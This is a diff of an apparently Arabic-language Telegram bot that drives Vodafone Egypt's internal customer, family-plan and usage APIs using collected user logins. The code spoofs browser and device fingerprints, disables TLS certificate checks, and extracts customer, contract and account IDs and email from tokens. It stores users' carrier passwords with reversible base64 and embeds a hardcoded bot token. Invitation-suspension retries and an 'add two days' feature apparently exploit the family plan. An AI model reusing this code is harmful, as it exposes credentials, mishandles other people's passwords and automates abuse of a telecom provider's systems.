@@ -1,3 +1,4 @@
+# -*- coding: utf-8 -*-
 import asyncio
 import json
 import logging
@@ -28,10 +29,22 @@ from telegram.ext import (
     MessageHandler, filters, ContextTypes, ConversationHandler
 )
 
+# كتم تحذيرات SSL للطلبات المباشرة
+try:
+    import urllib3
+    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+except Exception:
+    pass
+
 # ================== إعداد التوقيت المحلي (مصر) ==================
-CAIRO_TZ = ZoneInfo("Africa/Cairo")
+try:
+    CAIRO_TZ = ZoneInfo("Africa/Cairo")
+except Exception:
+    CAIRO_TZ = None
 
 def now_cairo() -> datetime:
+    if CAIRO_TZ is None:
+        return datetime.utcnow() + timedelta(hours=2)
     return datetime.now(CAIRO_TZ).replace(tzinfo=None)
 
 # ================== محرك البروكسي والشبكة الخارق ==================
@@ -87,22 +100,34 @@ def get_user_operation_lock(user_id: int) -> asyncio.Lock:
     return lock
 
 # ================== الإعدادات العامة ==================
-BOT_TOKEN = os.getenv("BOT_TOKEN", "8750833576:AAG4bLZ0tZZmn9Vzlum7S7iTpJkvhGCcAkc").strip()  # ضع التوكن في متغير البيئة فقط، ولا تحفظه داخل الملف
+BOT_TOKEN = os.getenv("BOT_TOKEN", "8750833576:AAG4bLZ0tZZmn9Vzlum7S7iTpJkvhGCcAkc").strip()
 ADMIN_ID = 1444139300
-# حفظ القاعدة داخل الـ Volume الدائم على Railway، أو محلياً إذا لم يتوفر المجلد
 DATA_DIR = Path("/data") if Path("/data").is_dir() else Path(".")
 DB_PATH = DATA_DIR / "family_bot.db"
 LOG_FILE = Path("bot_actions.log")
 MAINTENANCE_MODE = False
 TOKEN_REFRESH_THRESHOLD = 300
+MAX_SENDONLY_ATTEMPTS = 15  # الحد الأقصى لمحاولات تعليق الدعوتين
+
+GENERIC_ACCOUNT_NAMES = {"", "مستخدم", "بطل", "VF-app", "صديقي"}
 
 SYSTEM_TRANSLATIONS = {
     '14pt_Raya7Balak': 'ريح بالك كله 14 قرش',
+    '14PTS': '14 قرش',
+    '14pt': '14 قرش',
+    '100_100_Mokalamat': '100% مكالمات',
     'Flex_40': 'فليكس 40', 'Flex_60': 'فليكس 60', 'Flex_90': 'فليكس 90',
     'Flex_130': 'فليكس 130', 'Flex_260': 'فليكس 260',
     'Flex_45': 'فليكس 45', 'Flex_70': 'فليكس 70', 'Flex_100': 'فليكس 100',
     'Flex_150': 'فليكس 150', 'Flex_300': 'فليكس 300',
+    'Flex_Family_2021': 'فليكس فاميلي 2021',
+    'Flex_Family_2024': 'فليكس فاميلي 2024',
     'Flex_Family_Member': 'فليكس فاميلي', 'Flex_Family': 'فليكس فاميلي', 'Family_Flex': 'فليكس فاميلي',
+    'Flex_2021': 'فليكس 2021', 'Flex_2024': 'فليكس 2024',
+    '511': 'فليكس 40', '513': 'فليكس 60', '515': 'فليكس 90',
+    '517': 'فليكس 130', '523': 'فليكس 300',
+    '627': 'فليكس 45', '629': 'فليكس 70', '631': 'فليكس 100',
+    '633': 'فليكس 150', '637': 'فليكس 300',
 }
 
 logging.basicConfig(
@@ -162,13 +187,34 @@ def get_sticky_fingerprint(msisdn: Optional[str] = None) -> Dict[str, str]:
 def convert_to_local(phone: str) -> str:
     return "0" + phone[2:] if phone.startswith("20") and len(phone) == 12 else phone
 
+def _safe_str(val: Any) -> str:
+    """تحويل آمن لنص بدون إرجاع كلمة 'None'."""
+    return str(val).strip() if val is not None else ""
+
 def translate_system(system_name: Optional[str]) -> str:
+    """ترجمة اسم النظام الحقيقي لعرض عربي واضح (مطور من النسخة الجبارة)."""
     if not system_name:
         return "غير محدد"
+    raw = str(system_name).strip()
+    if not raw or raw.lower() == "none":
+        return "غير محدد"
+
+    m = re.match(r"^Flex[_\s]+(\d+)(?:[_\s]+(\d{4}))?$", raw, re.IGNORECASE)
+    if m:
+        tier, year = m.group(1), m.group(2)
+        return f"فليكس {tier}" + (f" ({year})" if year else "")
+
+    m_fam = re.match(r"^Flex[_\s]+Family[_\s]+(\d{4})$", raw, re.IGNORECASE)
+    if m_fam:
+        return f"فليكس فاميلي ({m_fam.group(1)})"
+
+    if raw in SYSTEM_TRANSLATIONS:
+        return SYSTEM_TRANSLATIONS[raw]
+
     for key, value in SYSTEM_TRANSLATIONS.items():
-        if key in system_name:
+        if key in raw:
             return value
-    return system_name
+    return raw.replace("_", " ")
 
 def validate_phone(number: str) -> Tuple[bool, str]:
     if not number.isdigit():
@@ -179,38 +225,93 @@ def validate_phone(number: str) -> Tuple[bool, str]:
         return False, "❌ الرقم يجب أن يبدأ بـ 01"
     return True, "✅"
 
-def extract_name_from_jwt(token: str, fallback_name: str = "صديقي") -> str:
-    """استخراج اسم صاحب الحساب من توكن فودافون (JWT) أو استخدام الاسم البديل"""
+# ================== محرك التعرف على اسم حساب أنا فودافون وبيانات الخط (من النسخة الجبارة) ==================
+def _clean_bearer(token: str) -> str:
+    return (token or "").replace("Bearer ", "").strip()
+
+def extract_jwt_userinfo(token: str) -> Dict[str, Any]:
+    """استخراج كل بيانات الحساب الأساسية بدقة من payload التوكن (JWT)."""
+    info: Dict[str, Any] = {}
     try:
-        clean_tok = token.replace("Bearer ", "").strip()
+        clean_tok = _clean_bearer(token)
         parts = clean_tok.split(".")
-        if len(parts) >= 2:
-            payload_b64 = parts[1]
-            payload_b64 += "=" * ((4 - len(payload_b64) % 4) % 4)
-            payload_json = base64.urlsafe_b64decode(payload_b64).decode("utf-8", errors="ignore")
-            data = json.loads(payload_json)
-            for key in ("given_name", "firstName", "name", "fullName", "customerName"):
-                val = data.get(key)
-                if val and isinstance(val, str) and not val.isdigit() and len(val.strip()) > 1:
-                    first_word = val.strip().split()[0]
-                    if not first_word.startswith("01") and not first_word.startswith("201"):
-                        return first_word
+        if len(parts) < 2:
+            return info
+
+        payload_b64 = parts[1] + "=" * ((4 - len(parts[1]) % 4) % 4)
+        data = json.loads(base64.urlsafe_b64decode(payload_b64).decode("utf-8", errors="ignore"))
+        if not isinstance(data, dict):
+            return info
+
+        ui = data.get("userInfo") if isinstance(data.get("userInfo"), dict) else {}
+
+        first = _safe_str(ui.get("firstName") or data.get("given_name"))
+        last = _safe_str(ui.get("lastName") or data.get("family_name"))
+        full_name = f"{first} {last}".strip()
+        if not full_name:
+            for key in ("name", "fullName", "customerName"):
+                cand = _safe_str(ui.get(key) or data.get(key))
+                if cand and not cand.isdigit() and not cand.startswith(("01", "201")):
+                    full_name = cand
+                    break
+
+        authorities = ui.get("authorities") if isinstance(ui.get("authorities"), list) else []
+        role = _safe_str(ui.get("contractRole")).upper()
+        is_owner = role == "OWNER" or "ROLE_OWNER" in authorities
+
+        info = {
+            "full_name": full_name,
+            "first_name": first,
+            "last_name": last,
+            "msisdn": _safe_str(ui.get("msisdn")),
+            "customer_id": _safe_str(ui.get("customerID")),
+            "contract_id": _safe_str(ui.get("contractId")),
+            "account_number": _safe_str(ui.get("accountNumber")),
+            "service_class_name": _safe_str(ui.get("serviceClassName")),
+            "service_class_code": _safe_str(ui.get("serviceClassCode") or data.get("serviceClassCode")),
+            "contract_sub_type": _safe_str(ui.get("contractSubType")),
+            "tariff_model_name": _safe_str(ui.get("tariffModelName")),
+            "customer_type": _safe_str(ui.get("customerType") or ui.get("contractType")),
+            "contract_status": _safe_str(ui.get("contractStatus")),
+            "email": _safe_str(ui.get("email") or data.get("email")),
+            "is_owner": is_owner,
+            "contract_role": role,
+        }
     except Exception:
         pass
-    return fallback_name.strip() if fallback_name and fallback_name.strip() else "بطل"
+    return info
+
+def extract_name_from_jwt(token: str, fallback_name: str = "صديقي") -> str:
+    """استخراج الاسم الكامل لصاحب حساب أنا فودافون من userInfo في التوكن."""
+    ui = extract_jwt_userinfo(token)
+    name = (ui.get("full_name") or "").strip()
+    if name and not name.isdigit() and not name.startswith(("01", "201")):
+        return name
+    return (fallback_name or "").strip()
+
+def extract_tariff_from_jwt(token: str) -> Optional[str]:
+    """استخراج اسم النظام الحقيقي (serviceClassName) من التوكن."""
+    ui = extract_jwt_userinfo(token)
+    return (
+        ui.get("service_class_name")
+        or ui.get("contract_sub_type")
+        or ui.get("tariff_model_name")
+        or ui.get("service_class_code")
+        or None
+    )
 
 # ================== قاعدة البيانات عالية التحمل (WAL Mode) ==================
 def get_db_connection():
-    # تحديد المجلد الذي يوجد فيه ملف البايثون الحالي
     base_dir = os.path.dirname(os.path.abspath(__file__))
-    
-    # دمج المسار مع اسم قاعدة البيانات
     db_path = os.path.join(base_dir, "database.db")
-    
-    # الاتصال بقاعدة البيانات
-    conn = sqlite3.connect(db_path)
+    conn = sqlite3.connect(db_path, timeout=30, check_same_thread=False)
+    try:
+        conn.execute("PRAGMA journal_mode=WAL;")
+        conn.execute("PRAGMA synchronous=NORMAL;")
+        conn.execute("PRAGMA busy_timeout=30000;")
+    except Exception:
+        pass
     return conn
-
 
 def encrypt_password(password: str) -> str:
     return base64.b64encode(password.encode()).decode()
@@ -253,7 +354,6 @@ def init_db() -> None:
     with get_db_connection() as conn:
         c = conn.cursor()
         c.execute('''CREATE TABLE IF NOT EXISTS users (telegram_id INTEGER PRIMARY KEY, phone TEXT, access_token TEXT, token_expiry TEXT, account_name TEXT DEFAULT '')''')
-        # ترقية تلقائية لجدول users إذا كان قديماً ولا يحتوي على عمود account_name
         try:
             c.execute("ALTER TABLE users ADD COLUMN account_name TEXT DEFAULT ''")
         except Exception:
@@ -406,9 +506,10 @@ def get_stats() -> Dict[str, int]:
     }
 
 def save_number(telegram_id: int, number: str, account_name: str = "") -> None:
+    clean_name = (account_name or "").strip()
     with get_db_connection() as conn:
-        if account_name:
-            conn.execute("INSERT OR REPLACE INTO saved_numbers (telegram_id, number, account_name) VALUES (?, ?, ?)", (telegram_id, number, account_name))
+        if clean_name and clean_name not in GENERIC_ACCOUNT_NAMES:
+            conn.execute("INSERT OR REPLACE INTO saved_numbers (telegram_id, number, account_name) VALUES (?, ?, ?)", (telegram_id, number, clean_name))
         else:
             conn.execute("INSERT OR IGNORE INTO saved_numbers (telegram_id, number, account_name) VALUES (?, ?, '')", (telegram_id, number))
         conn.commit()
@@ -447,27 +548,38 @@ def get_valid_token(user_id: int, number: str) -> Optional[str]:
     return None
 
 def save_user(telegram_id: int, phone: str, token: str, expiry: datetime, account_name: str = "") -> None:
-    if not account_name:
-        account_name = get_saved_account_name(telegram_id, phone) or "مستخدم"
+    clean_name = (account_name or "").strip()
+    if clean_name in GENERIC_ACCOUNT_NAMES:
+        jwt_name = extract_name_from_jwt(token, "")
+        if jwt_name and jwt_name not in GENERIC_ACCOUNT_NAMES:
+            clean_name = jwt_name
+        else:
+            saved_name = get_saved_account_name(telegram_id, phone)
+            clean_name = saved_name if saved_name and saved_name not in GENERIC_ACCOUNT_NAMES else "صديقي"
     with get_db_connection() as conn:
         conn.execute(
             'INSERT OR REPLACE INTO users (telegram_id, phone, access_token, token_expiry, account_name) VALUES (?, ?, ?, ?, ?)',
-            (telegram_id, phone, token, expiry.isoformat(), account_name)
+            (telegram_id, phone, token, expiry.isoformat(), clean_name)
         )
         conn.commit()
     save_token(telegram_id, phone, token, expiry)
-    save_number(telegram_id, phone, account_name)
+    save_number(telegram_id, phone, clean_name)
 
 def get_user(telegram_id: int) -> Optional[Dict[str, Any]]:
     with get_db_connection() as conn:
         row = conn.execute('SELECT phone, access_token, token_expiry, account_name FROM users WHERE telegram_id = ?', (telegram_id,)).fetchone()
     if row:
         phone, token, expiry_str, acc_name = row
+        clean_name = (acc_name or "").strip()
+        if clean_name in GENERIC_ACCOUNT_NAMES:
+            jwt_name = extract_name_from_jwt(token or "", "")
+            if jwt_name and jwt_name not in GENERIC_ACCOUNT_NAMES:
+                clean_name = jwt_name
         return {
             'phone': phone,
             'access_token': token,
             'token_expiry': datetime.fromisoformat(expiry_str),
-            'account_name': acc_name or "VF-app"
+            'account_name': clean_name or "صديقي"
         }
     return None
 
@@ -476,7 +588,7 @@ def delete_user(telegram_id: int) -> None:
         conn.execute('DELETE FROM users WHERE telegram_id = ?', (telegram_id,))
         conn.commit()
 
-# ================== API فودافون الأساسي (مع البصمة الثابتة) ==================
+# ================== API فودافون الأساسي (مع البصمة الثابتة وبوابة الويب) ==================
 def build_base_headers(additional: Optional[Dict[str, str]] = None) -> Dict[str, str]:
     msisdn = additional.get('msisdn') if additional else None
     fp = get_sticky_fingerprint(msisdn)
@@ -498,31 +610,119 @@ def build_base_headers(additional: Optional[Dict[str, str]] = None) -> Dict[str,
         headers.update(additional)
     return headers
 
-async def fetch_vodafone_customer_name(token: str, phone: str, fallback_name: str = "صديقي") -> str:
-    """يجلب اسم صاحب الخط من توكن فودافون أو بروفايل العميل، أو يعود لاسم تليجرام"""
-    jwt_name = extract_name_from_jwt(token, "")
-    if jwt_name:
-        return jwt_name
-    headers = build_base_headers({'Authorization': f'Bearer {token}', 'msisdn': phone})
-    def sync_fetch_profile():
+def build_web_headers(
+    msisdn: Optional[str] = None,
+    token: Optional[str] = None,
+    *,
+    lang: str = "EN",
+    referer: str = "https://web.vodafone.com.eg/spa/profile",
+    extra: Optional[Dict[str, str]] = None,
+) -> Dict[str, str]:
+    """هيدرات بوابة الويب المطابقة لريكوستات web.vodafone.com.eg (من النسخة الجبارة)."""
+    fp = get_sticky_fingerprint(msisdn)
+    headers = {
+        "User-Agent": (
+            "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/157.0.0.0 Mobile Safari/537.36"
+        ),
+        "Accept": "application/json",
+        "Content-Type": "application/json",
+        "Accept-Language": lang,
+        "Origin": "https://web.vodafone.com.eg",
+        "Referer": referer,
+        "DNT": "1",
+        "clientId": "WebsiteConsumer",
+        "device-id": fp["device_id"],
+        "digitalId": fp["digital_id"],
+    }
+    if msisdn:
+        headers["msisdn"] = msisdn
+    if token:
+        headers["Authorization"] = f"Bearer {_clean_bearer(token)}"
+    if extra:
+        headers.update(extra)
+    return headers
+
+async def get_line_info(token: str, msisdn: str) -> Dict[str, Any]:
+    """جلب الاسم الحقيقي وبيانات حساب أنا فودافون من بوابة الويب مع بديل الموبايل والتوكن."""
+    jwt_info = extract_jwt_userinfo(token)
+    query = f"?@type=userProfile&$.resources[?(@resourceType=='MSISDN')].IDs[0].value={msisdn}"
+
+    def _sync_fetch():
+        # المحاولة الأساسية عبر بوابة الويب
+        web_headers = build_web_headers(
+            msisdn, token, lang="EN", referer="https://web.vodafone.com.eg/spa/profile"
+        )
         try:
-            resp = HTTP_SESSION.get(
-                f'https://mobile.vodafone.com.eg/services/dxl/customer/customer/{phone}',
-                headers=headers, timeout=6
+            r_web = WEB_HTTP_SESSION.get(
+                f"https://web.vodafone.com.eg/services/dxl/sam/serviceAccountManagement/v1/serviceAccount{query}",
+                headers=web_headers, timeout=15, verify=False
             )
-            if resp.status_code == 200:
-                data = resp.json()
-                if isinstance(data, dict):
-                    name = data.get('name') or data.get('givenName') or data.get('fullName')
-                    if name and isinstance(name, str) and not name.isdigit():
-                        return name.strip().split()[0]
+            if r_web.status_code == 200:
+                d = r_web.json()
+                if isinstance(d, list) and d:
+                    return d
         except Exception:
             pass
-        return ""
-    profile_name = await asyncio.to_thread(sync_fetch_profile)
-    if profile_name:
-        return profile_name
-    return fallback_name.strip() if fallback_name and fallback_name.strip() else "VF-app"
+
+        # بديل تلقائي على سيرفر الموبايل
+        mob_headers = build_base_headers({
+            "Authorization": f"Bearer {_clean_bearer(token)}",
+            "msisdn": msisdn,
+            "api-version": "v2",
+        })
+        try:
+            r_mob = HTTP_SESSION.get(
+                f"https://mobile.vodafone.com.eg/services/dxl/sam/serviceAccountManagement/v1/serviceAccount{query}",
+                headers=mob_headers, timeout=15, verify=False
+            )
+            if r_mob.status_code == 200:
+                d = r_mob.json()
+                if isinstance(d, list) and d:
+                    return d
+        except Exception:
+            pass
+        return None
+
+    data = await asyncio.to_thread(_sync_fetch)
+    if not data:
+        if jwt_info.get("full_name") or jwt_info.get("customer_id"):
+            return {
+                "success": True,
+                "full_name": jwt_info.get("full_name", ""),
+                "msisdn": msisdn,
+                "customer_id": jwt_info.get("customer_id", ""),
+            }
+        return {"success": False}
+
+    user_info = data[0] if isinstance(data[0], dict) else {}
+    contacts = user_info.get("contact") if isinstance(user_info.get("contact"), list) else []
+    contact = contacts[0] if contacts and isinstance(contacts[0], dict) else {}
+
+    first = _safe_str(contact.get("contactFirstName"))
+    last = _safe_str(contact.get("contactLastName"))
+    profile_name = f"{first} {last}".strip()
+    jwt_name = jwt_info.get("full_name", "")
+    full_name = jwt_name if len(jwt_name) > len(profile_name) else (profile_name or jwt_name)
+
+    return {
+        "success": True,
+        "full_name": full_name,
+        "msisdn": msisdn,
+        "customer_id": jwt_info.get("customer_id", ""),
+    }
+
+async def fetch_vodafone_customer_name(token: str, phone: str, fallback_name: str = "صديقي") -> str:
+    """يجلب الاسم الحقيقي لصاحب حساب أنا فودافون من التوكن أو بروفايل العميل (النسخة الجبارة)."""
+    jwt_name = extract_name_from_jwt(token, "")
+    if jwt_name and jwt_name not in GENERIC_ACCOUNT_NAMES:
+        return jwt_name
+    info = await get_line_info(token, phone)
+    if info and info.get("success") and (info.get("full_name") or "").strip():
+        cand = str(info["full_name"]).strip()
+        if cand and not cand.isdigit() and not cand.startswith(("01", "201")):
+            return cand
+    return fallback_name.strip() if fallback_name and fallback_name.strip() else "صديقي"
 
 async def login_vodafone(phone: str, password: str) -> Tuple[str, datetime]:
     headers = build_base_headers({'Content-Type': 'application/x-www-form-urlencoded', 'silentLogin': 'true', 'msisdn': phone})
@@ -537,7 +737,7 @@ async def login_vodafone(phone: str, password: str) -> Tuple[str, datetime]:
     return token, expiry
 
 async def get_family_members(access_token: str, msisdn: str) -> Dict[str, List[Dict[str, Any]]]:
-    headers = build_base_headers({'Authorization': f'Bearer {access_token}', 'api-version': 'v2', 'msisdn': msisdn})
+    headers = build_base_headers({'Authorization': f'Bearer {_clean_bearer(access_token)}', 'api-version': 'v2', 'msisdn': msisdn})
     def sync_get():
         return HTTP_SESSION.get('https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup', params={'type': 'Family'}, headers=headers, timeout=30)
     resp = await asyncio.to_thread(sync_get)
@@ -569,7 +769,7 @@ async def get_family_members(access_token: str, msisdn: str) -> Dict[str, List[D
     return {'active': active, 'pending': [{'phone': phone, 'flex': flexes[0], 'count': len(flexes)} for phone, flexes in pending_dict.items()]}
 
 async def send_invitation(token: str, owner_msisdn: str, member_phone: str, percentage: int) -> bool:
-    headers = build_base_headers({'Authorization': f'Bearer {token}', 'msisdn': owner_msisdn})
+    headers = build_base_headers({'Authorization': f'Bearer {_clean_bearer(token)}', 'msisdn': owner_msisdn})
     json_data = {'category': [{'listHierarchyId': 'PackageID', 'value': '523'}, {'listHierarchyId': 'TemplateID', 'value': '47'}, {'listHierarchyId': 'TierID', 'value': '523'}], 'parts': {'characteristicsValue': {'characteristicsValue': [{'characteristicName': 'quotaDist1', 'type': 'percentage', 'value': str(percentage)}]}, 'member': [{'id': [{'schemeName': 'MSISDN', 'value': owner_msisdn}], 'type': 'Owner'}, {'id': [{'schemeName': 'MSISDN', 'value': member_phone}], 'type': 'Member'}]}, 'type': 'SendInvitation'}
     def sync_post():
         return HTTP_SESSION.post('https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup', headers=headers, json=json_data, timeout=30)
@@ -577,7 +777,7 @@ async def send_invitation(token: str, owner_msisdn: str, member_phone: str, perc
     return resp.status_code in (200, 201)
 
 async def accept_invitation(member_token: str, member_phone: str, owner_msisdn: str) -> bool:
-    headers = build_base_headers({'api_id': 'APP', 'Authorization': f'Bearer {member_token}', 'msisdn': member_phone})
+    headers = build_base_headers({'api_id': 'APP', 'Authorization': f'Bearer {_clean_bearer(member_token)}', 'msisdn': member_phone})
     json_data = {'category': [{'listHierarchyId': 'TemplateID', 'value': '47'}], 'name': 'FlexFamily', 'parts': {'member': [{'id': [{'schemeName': 'MSISDN', 'value': owner_msisdn}], 'type': 'Owner'}, {'id': [{'schemeName': 'MSISDN', 'value': member_phone}], 'type': 'Member'}]}, 'type': 'AcceptInvitation'}
     def sync_patch():
         return WEB_HTTP_SESSION.patch('https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup', headers=headers, json=json_data, timeout=30)
@@ -585,7 +785,7 @@ async def accept_invitation(member_token: str, member_phone: str, owner_msisdn: 
     return resp.status_code in (200, 201)
 
 async def update_quota(token: str, owner_msisdn: str, member_phone: str, percentage: int) -> bool:
-    headers = build_base_headers({'Authorization': f'Bearer {token}', 'msisdn': owner_msisdn})
+    headers = build_base_headers({'Authorization': f'Bearer {_clean_bearer(token)}', 'msisdn': owner_msisdn})
     json_data = {'category': [{'listHierarchyId': 'TemplateID', 'value': '47'}], 'createdBy': {'value': 'MobileApp'}, 'parts': {'characteristicsValue': {'characteristicsValue': [{'characteristicName': 'quotaDist1', 'type': 'percentage', 'value': str(percentage)}]}, 'member': [{'id': [{'schemeName': 'MSISDN', 'value': owner_msisdn}], 'type': 'Owner'}, {'id': [{'schemeName': 'MSISDN', 'value': member_phone}], 'type': 'Member'}]}, 'type': 'QuotaRedistribution'}
     def sync_patch():
         return WEB_HTTP_SESSION.patch('https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup', headers=headers, json=json_data, timeout=30)
@@ -593,7 +793,7 @@ async def update_quota(token: str, owner_msisdn: str, member_phone: str, percent
     return resp.status_code in (200, 201)
 
 async def remove_member(token: str, owner_msisdn: str, member_phone: str) -> bool:
-    headers = build_base_headers({'Authorization': f'Bearer {token}', 'msisdn': owner_msisdn})
+    headers = build_base_headers({'Authorization': f'Bearer {_clean_bearer(token)}', 'msisdn': owner_msisdn})
     json_data = {'category': [{'listHierarchyId': 'TemplateID', 'value': '47'}], 'createdBy': {'value': 'MobileApp'}, 'parts': {'characteristicsValue': {'characteristicsValue': [{'characteristicName': 'Disconnect', 'value': '0'}, {'characteristicName': 'LastMemberDeletion', 'value': '1'}]}, 'member': [{'id': [{'schemeName': 'MSISDN', 'value': owner_msisdn}], 'type': 'Owner'}, {'id': [{'schemeName': 'MSISDN', 'value': member_phone}], 'type': 'Member'}]}, 'type': 'FamilyRemoveMember'}
     def sync_patch():
         return WEB_HTTP_SESSION.patch('https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup', headers=headers, json=json_data, timeout=30)
@@ -601,7 +801,7 @@ async def remove_member(token: str, owner_msisdn: str, member_phone: str) -> boo
     return resp.status_code in (200, 201)
 
 async def cancel_invitation(token: str, owner_msisdn: str, member_phone: str) -> bool:
-    headers = build_base_headers({'Authorization': f'Bearer {token}', 'msisdn': owner_msisdn})
+    headers = build_base_headers({'Authorization': f'Bearer {_clean_bearer(token)}', 'msisdn': owner_msisdn})
     json_data = {'category': [{'listHierarchyId': 'TemplateID', 'value': '0'}], 'createdBy': {'value': 'MobileApp'}, 'name': 'FlexFamily', 'parts': {'member': [{'id': [{'schemeName': 'MSISDN', 'value': member_phone}], 'type': 'Member'}, {'id': [{'schemeName': 'MSISDN', 'value': owner_msisdn}], 'type': 'Owner'}]}, 'type': 'CancelInvitation'}
     def sync_patch():
         return WEB_HTTP_SESSION.patch('https://mobile.vodafone.com.eg/services/dxl/cg/customerGroupAPI/customerGroup', headers=headers, json=json_data, timeout=30)
@@ -609,7 +809,7 @@ async def cancel_invitation(token: str, owner_msisdn: str, member_phone: str) ->
     return resp.status_code in (200, 201)
 
 async def get_owner_remaining(token: str, phone: str) -> Optional[str]:
-    headers = build_base_headers({'api-host': 'usageConsumptionHost', 'useCase': 'aggregated', 'Authorization': f'Bearer {token}', 'msisdn': phone})
+    headers = build_base_headers({'api-host': 'usageConsumptionHost', 'useCase': 'aggregated', 'Authorization': f'Bearer {_clean_bearer(token)}', 'msisdn': phone})
     def sync_get():
         return HTTP_SESSION.get('https://mobile.vodafone.com.eg/services/dxl/usage/usageConsumptionReport', params={'@type': 'aggregated', 'bucket.product.publicIdentifier': phone}, headers=headers, timeout=15)
     resp = await asyncio.to_thread(sync_get)
@@ -644,7 +844,7 @@ async def get_owner_remaining(token: str, phone: str) -> Optional[str]:
         return None
 
 async def get_member_consumption_from_owner(owner_token: str, owner_phone: str, member_phone: str) -> Optional[Dict[str, str]]:
-    headers = build_base_headers({'api-host': 'usageConsumptionHost', 'useCase': 'familyDetailed', 'Authorization': f'Bearer {owner_token}', 'msisdn': owner_phone})
+    headers = build_base_headers({'api-host': 'usageConsumptionHost', 'useCase': 'familyDetailed', 'Authorization': f'Bearer {_clean_bearer(owner_token)}', 'msisdn': owner_phone})
     def sync_get():
         return HTTP_SESSION.get('https://mobile.vodafone.com.eg/services/dxl/usage/usageConsumptionReport', params={'@type': 'familyDetailed', 'bucket.product.publicIdentifier': member_phone}, headers=headers, timeout=15)
     resp = await asyncio.to_thread(sync_get)
@@ -704,7 +904,8 @@ async def ensure_valid_session(update: Update, user_id: int) -> Optional[Dict[st
     if saved_password:
         try:
             token, expiry = await login_vodafone(user['phone'], saved_password)
-            save_user(user_id, user['phone'], token, expiry, user.get('account_name', ''))
+            acc_name = await fetch_vodafone_customer_name(token, user['phone'], user.get('account_name', ''))
+            save_user(user_id, user['phone'], token, expiry, acc_name)
             return get_user(user_id)
         except Exception as e:
             log_action(user_id, "AUTO_SESSION_REFRESH_FAIL", str(e))
@@ -719,7 +920,7 @@ async def show_login_screen(update: Update, user_id: int, context: Optional[Cont
         keyboard = []
         for num in saved_numbers:
             acc_name = get_saved_account_name(user_id, num)
-            label = f"{num} ({acc_name})" if acc_name else num
+            label = f"{num} ({acc_name})" if acc_name and acc_name not in GENERIC_ACCOUNT_NAMES else num
             if get_valid_token(user_id, num):
                 label += " 🔑"
             keyboard.append([InlineKeyboardButton(label, callback_data=f"use_num_{num}")])
@@ -728,6 +929,106 @@ async def show_login_screen(update: Update, user_id: int, context: Optional[Cont
     else:
         await send_message(update, user_id, "يرجى تسجيل الدخول أولاً.\nأرسل رقم هاتفك (مثال: 01012345678)")
         user_states[user_id] = {'state': 'login_phone'}
+# ================== أدوات مساعدة هندسية (تنسيق + شريط تقدم + كاش اللوحة السريعة) ==================
+QUICK_DASH_CACHE: Dict[str, Tuple[datetime, Dict[str, Any]]] = {}
+QUICK_DASH_TTL_SECONDS = 60
+
+def _safe_md(text: Any) -> str:
+    """حماية النصوص الديناميكية (مثل اسم الحساب) من كسر تنسيق Markdown في تليجرام."""
+    s = str(text or "")
+    for ch in ("\\", "*", "_", "`", "["):
+        s = s.replace(ch, "")
+    return s.strip()
+
+def progress_bar(current: int, total: int, width: int = 10) -> str:
+    """شريط تقدم نصي أنيق (▰▱) لمتابعة محاولات تعليق الدعوتين."""
+    if total <= 0:
+        return "▱" * width + " 0%"
+    pct = max(0.0, min(100.0, (current / total) * 100.0))
+    filled = int(round(width * pct / 100.0))
+    return "▰" * filled + "▱" * (width - filled) + f" {pct:.0f}%"
+
+async def safe_delete_message(message: Any) -> None:
+    """مسح رسائل كلمات المرور تلقائياً لحماية خصوصية المستخدم ونظافة الشات."""
+    if not message:
+        return
+    try:
+        await message.delete()
+    except Exception:
+        pass
+
+async def get_quick_account_snapshot(token: str, phone: str, force: bool = False) -> Dict[str, Any]:
+    """جلب النظام الحقيقي والرصيد الأساسي بسرعة مع كاش 60 ثانية لتخفيف الضغط على فودافون."""
+    now = now_cairo()
+    cached = QUICK_DASH_CACHE.get(phone)
+    if cached and not force and (now - cached[0]).total_seconds() < QUICK_DASH_TTL_SECONDS:
+        return cached[1]
+
+    jwt_info = extract_jwt_userinfo(token)
+    system_name = translate_system(extract_tariff_from_jwt(token))
+
+    def _sync_balance() -> Optional[float]:
+        params = {"bucket.product.publicIdentifier": phone, "@type": "aggregated"}
+        web_headers = build_web_headers(phone, token, lang="AR", referer="https://web.vodafone.com.eg/spa/flexHome")
+        data = None
+        try:
+            r = WEB_HTTP_SESSION.get(
+                "https://web.vodafone.com.eg/services/dxl/usage/usageConsumptionReport",
+                params=params, headers=web_headers, timeout=10, verify=False
+            )
+            if r.status_code == 200:
+                d = r.json()
+                if isinstance(d, list):
+                    data = d
+        except Exception:
+            pass
+
+        if data is None:
+            mob_headers = build_base_headers({
+                "Authorization": f"Bearer {_clean_bearer(token)}",
+                "msisdn": phone,
+                "api-host": "usageConsumptionHost",
+                "useCase": "aggregated",
+                "api-version": "v2",
+            })
+            try:
+                r2 = HTTP_SESSION.get(
+                    "https://mobile.vodafone.com.eg/services/dxl/usage/usageConsumptionReport",
+                    params=params, headers=mob_headers, timeout=10, verify=False
+                )
+                if r2.status_code == 200:
+                    d2 = r2.json()
+                    if isinstance(d2, list):
+                        data = d2
+            except Exception:
+                pass
+
+        if not isinstance(data, list):
+            return None
+
+        for section in data:
+            if not isinstance(section, dict) or str(section.get("@type") or "") != "Tariff":
+                continue
+            for bucket in section.get("bucket") or []:
+                if not isinstance(bucket, dict):
+                    continue
+                for bb in bucket.get("bucketBalance") or []:
+                    if isinstance(bb, dict) and bb.get("@type") == "Remaining":
+                        amt = (bb.get("remainingValue") or {}).get("amount")
+                        if isinstance(amt, (int, float)):
+                            return float(amt)
+        return None
+
+    balance = await asyncio.to_thread(_sync_balance)
+    snapshot = {
+        "system": system_name,
+        "balance": balance,
+        "customer_id": jwt_info.get("customer_id") or "—",
+        "contract_id": jwt_info.get("contract_id") or "—",
+        "contract_status": jwt_info.get("contract_status") or "—",
+    }
+    QUICK_DASH_CACHE[phone] = (now, snapshot)
+    return snapshot
 
 # ================== تزويد يومين ==================
 async def add_two_days(update: Update, user_id: int, context: Optional[ContextTypes.DEFAULT_TYPE], target_phone: Optional[str] = None) -> None:
